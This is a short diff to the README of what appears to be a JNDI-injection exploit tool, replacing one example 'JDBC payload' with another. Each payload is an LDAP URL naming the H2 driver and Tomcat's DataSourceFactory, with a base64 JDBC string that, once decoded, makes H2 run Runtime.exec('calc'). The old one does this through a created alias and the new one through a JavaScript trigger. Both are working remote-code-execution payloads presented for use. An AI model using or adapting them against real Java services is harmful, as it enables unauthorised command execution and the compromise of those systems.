@@ -46,7 +46,7 @@ org.apache.tomcat.jdbc.pool.DataSourceFactory
 自行构造任意JDBC Payload
 
 ```示例
-ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSourceFactory/base64/amRiYzpoMjptZW06dGVzdGRiO1RSQUNFX0xFVkVMX1NZU1RFTV9PVVQ9MztJTklUPUNSRUFURSBBTElBUyBFWEVDIEFTICd2b2lkIGNtZF9leGVjKFN0cmluZyBjbWQpIHRocm93cyBqYXZhLmxhbmcuRXhjZXB0aW9uIHtSdW50aW1lLmdldFJ1bnRpbWUoKS5leGVjKGNtZClcO30nXDtDQUxMIEVYRUMgKCdjYWxjJylcOw==
+ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSourceFactory/base64/amRiYzpoMjptZW06dGVzdDtNT0RFPU1TU1FMU2VydmVyO2luaXQ9Q1JFQVRFIFRSSUdHRVIgdGVzdCBCRUZPUkUgU0VMRUNUIE9OIElORk9STUFUSU9OX1NDSEVNQS5UQUJMRVMgQVMgJy8vamF2YXNjcmlwdApqYXZhLmxhbmcuUnVudGltZS5nZXRSdW50aW1lKCkuZXhlYygiY2FsYyIpJw==
 ```
 
 # jdbcBypass2
